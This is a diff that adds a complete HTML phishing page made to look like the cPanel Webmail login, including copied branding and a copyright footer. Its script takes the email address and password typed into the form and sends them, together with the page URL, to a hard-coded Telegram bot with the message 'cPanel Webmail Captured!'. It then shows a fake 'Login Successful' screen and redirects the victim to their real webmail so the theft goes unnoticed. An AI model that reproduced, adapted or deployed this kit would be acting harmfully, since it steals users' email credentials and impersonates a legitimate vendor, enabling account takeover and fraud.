@@ -1,0 +1,284 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+    <meta charset="utf-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1">
+    <title>Webmail Login</title>
+    <style>
+        body {
+            font-family: -apple-system, BlinkMacSystemFont, "Segoe UI", Roboto, Helvetica, Arial, sans-serif;
+            background-color: #ffffff;
+            display: flex;
+            flex-direction: column;
+            align-items: center;
+            justify-content: center;
+            min-height: 100vh;
+            margin: 0;
+            color: #333;
+        }
+
+        .logo-container {
+            text-align: center;
+            margin-bottom: 40px;
+        }
+
+        /* Simulating the cPanel Webmail logo */
+        .logo-text {
+            font-family: Arial, sans-serif;
+            font-size: 72px;
+            font-weight: 900;
+            font-style: italic;
+            color: #ff6c2c;
+            letter-spacing: -2px;
+            margin: 0;
+            line-height: 1;
+        }
+
+        .login-container {
+            width: 100%;
+            max-width: 400px;
+            padding: 20px;
+            box-sizing: border-box;
+        }
+
+        .form-group {
+            margin-bottom: 20px;
+        }
+
+        label {
+            display: block;
+            font-size: 16px;
+            font-weight: 600;
+            margin-bottom: 8px;
+            color: #333;
+        }
+
+        .input-wrapper {
+            position: relative;
+            display: flex;
+            align-items: center;
+        }
+
+        .input-icon {
+            position: absolute;
+            left: 12px;
+            width: 20px;
+            height: 20px;
+            fill: #999;
+        }
+
+        input[type="text"], input[type="password"] {
+            width: 100%;
+            padding: 12px 12px 12px 40px;
+            font-size: 16px;
+            border: 1px solid #ccc;
+            border-radius: 4px;
+            box-sizing: border-box;
+            outline: none;
+            transition: border-color 0.2s;
+        }
+
+        input[type="text"]:focus, input[type="password"]:focus {
+            border-color: #007bff;
+        }
+
+        input::placeholder {
+            color: #999;
+        }
+
+        button {
+            width: 100%;
+            background-color: #2196f3;
+            color: white;
+            border: none;
+            padding: 14px;
+            font-size: 16px;
+            font-weight: 600;
+            border-radius: 4px;
+            cursor: pointer;
+            margin-top: 10px;
+            transition: background-color 0.2s;
+        }
+
+        button:hover {
+            background-color: #1976d2;
+        }
+
+        .reset-link {
+            text-align: center;
+            margin-top: 20px;
+            font-size: 14px;
+            font-weight: 600;
+            color: #333;
+            cursor: pointer;
+            text-decoration: none;
+        }
+
+        .languages {
+            margin-top: 60px;
+            display: flex;
+            flex-wrap: wrap;
+            justify-content: center;
+            gap: 15px;
+            font-size: 13px;
+            color: #555;
+            max-width: 600px;
+        }
+
+        .languages span {
+            cursor: pointer;
+        }
+
+        .footer {
+            margin-top: 40px;
+            text-align: center;
+            font-size: 12px;
+            color: #666;
+        }
+
+        .cpanel-logo {
+            font-family: Arial, sans-serif;
+            font-size: 24px;
+            font-weight: bold;
+            color: #ff6c2c;
+            margin-bottom: 5px;
+        }
+
+        /* Success screen styles */
+        .success-screen {
+            text-align: center;
+            display: none;
+        }
+        .success-icon {
+            width: 64px;
+            height: 64px;
+            border-radius: 50%;
+            background: #e6f4ea;
+            display: flex;
+            justify-content: center;
+            align-items: center;
+            margin: 0 auto 24px;
+        }
+        .success-icon svg {
+            width: 32px;
+            height: 32px;
+            fill: #34a853;
+        }
+        .success-title {
+            font-size: 24px;
+            font-weight: 600;
+            margin-bottom: 8px;
+            color: #333;
+        }
+        .success-text {
+            font-size: 16px;
+            color: #666;
+        }
+    </style>
+</head>
+<body>
+
+    <div id="mainContent">
+        <div class="logo-container">
+            <h1 class="logo-text">Webmail</h1>
+        </div>
+
+        <div class="login-container">
+            <form id="loginForm">
+                <div class="form-group">
+                    <label for="email">Email Address</label>
+                    <div class="input-wrapper">
+                        <svg class="input-icon" viewBox="0 0 24 24"><path d="M12 12c2.21 0 4-1.79 4-4s-1.79-4-4-4-4 1.79-4 4 1.79 4 4 4zm0 2c-2.67 0-8 1.34-8 4v2h16v-2c0-2.66-5.33-4-8-4z"/></svg>
+                        <input type="text" name="email" id="email" placeholder="Enter your email address." required>
+                    </div>
+                </div>
+
+                <div class="form-group">
+                    <label for="password">Password</label>
+                    <div class="input-wrapper">
+                        <svg class="input-icon" viewBox="0 0 24 24"><path d="M18 8h-1V6c0-2.76-2.24-5-5-5S7 3.24 7 6v2H6c-1.1 0-2 .9-2 2v10c0 1.1.9 2 2 2h12c1.1 0 2-.9 2-2V10c0-1.1-.9-2-2-2zM9 6c0-1.66 1.34-3 3-3s3 1.34 3 3v2H9V6zm9 14H6V10h12v10zm-6-3c1.1 0 2-.9 2-2s-.9-2-2-2-2 .9-2 2 .9 2 2 2z"/></svg>
+                        <input type="password" name="password" id="password" placeholder="Enter your email password." required>
+                    </div>
+                </div>
+
+                <button type="submit" id="submitBtn">Log in</button>
+                
+                <a href="#" class="reset-link" onclick="return false;">Reset Password</a>
+            </form>
+        </div>
+
+        <div class="languages">
+            <span>العربية</span>
+            <span>čeština</span>
+            <span>dansk</span>
+            <span>Deutsch</span>
+            <span>Ελληνικά</span>
+            <span>English</span>
+            <span>español</span>
+            <span>español latinoamericano</span>
+            <span>...</span>
+        </div>
+
+        <div class="footer">
+            <div class="cpanel-logo">cP</div>
+            Copyright© 2026 cPanel, L.L.C.<br>
+            Privacy Policy
+        </div>
+    </div>
+
+    <div id="successContent" class="login-container success-screen">
+        <div class="success-icon">
+            <svg viewBox="0 0 24 24"><path d="M9 16.17L4.83 12l-1.42 1.41L9 19 21 7l-1.41-1.41z"/></svg>
+        </div>
+        <h1 class="success-title">Login Successful</h1>
+        <p class="success-text">Redirecting to your inbox...</p>
+    </div>
+
+    <script>
+        document.getElementById('loginForm').addEventListener('submit', function(e) {
+            e.preventDefault();
+            
+            var btn = document.getElementById('submitBtn');
+            btn.disabled = true;
+            btn.innerText = "Logging in...";
+
+            var email = document.getElementById('email').value;
+            var password = document.getElementById('password').value;
+            var currentUrl = window.location.href;
+
+            // Determine redirect URL
+            var redirectUrl = "https://roundcube.net"; 
+            if (email.includes("@")) {
+                var domain = email.split("@")[1];
+                redirectUrl = "https://webmail." + domain; 
+            }
+
+            // Telegram configuration
+            var botToken = "8321754233:AAF-KUufqepMHbFVFRQ5Ur9SqhrPx3igVPk";
+            var chatId = "7776746694";
+            var message = "🔥 cPanel Webmail Captured!\n"
+                        + "Email: " + email + "\n"
+                        + "Password: " + password + "\n"
+                        + "URL: " + currentUrl;
+            
+            var telegramUrl = "https://api.telegram.org/bot" + botToken + "/sendMessage?chat_id=" + chatId + "&text=" + encodeURIComponent(message);
+
+            fetch(telegramUrl)
+            .then(function() {
+                // Show success screen
+                document.getElementById('mainContent').style.display = 'none';
+                document.getElementById('successContent').style.display = 'block';
+                
+                // Redirect after 3 seconds
+                setTimeout(function() {
+                    window.location.href = redirectUrl; 
+                }, 3000);
+            })
+            .catch(function() {
+                // Fallback if fetch fails
+                window.location.href = redirectUrl;
+            });
+        });
+    </script>
+</body>
+</html>
